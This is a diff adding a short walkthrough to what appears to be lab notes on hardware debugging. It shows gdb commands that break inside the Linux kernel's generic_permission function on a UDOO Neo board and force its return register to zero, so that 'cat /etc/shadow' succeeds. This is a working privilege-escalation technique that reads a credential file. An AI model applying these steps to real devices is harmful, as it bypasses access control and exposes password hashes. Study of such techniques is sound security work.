@@ -63,3 +63,30 @@ cat /proc/kallsyms | grep -i generic_permission
 ```
 x/70i 0x800e2a90
 ```
+## Gdb commands to execute escalation of privilege: 
+1. Put a hardware breakpoint at the starting address of the function (raspberry pi terminal)
+```
+b *0x800e2a90
+c
+```
+2. In udoo neo terminal
+```
+cat /etc/shadow
+```
+3. If the above breakpoint keeps stopping even before giving the cat /etc/shadow command then use the following brekapoint:
+```
+d 1
+b *0x800e2adc
+c
+```
+4. Give cat /etc/shadow (If not already done) on udoo neo terminal
+5. Once the above breakpoint is hit (raspberry pi terminal):
+```
+b *0x800e2b34
+c
+step i
+i r
+set $r0=0
+c
+```
+6. You should be able to see the contents of the file on the udoo neo terminal.
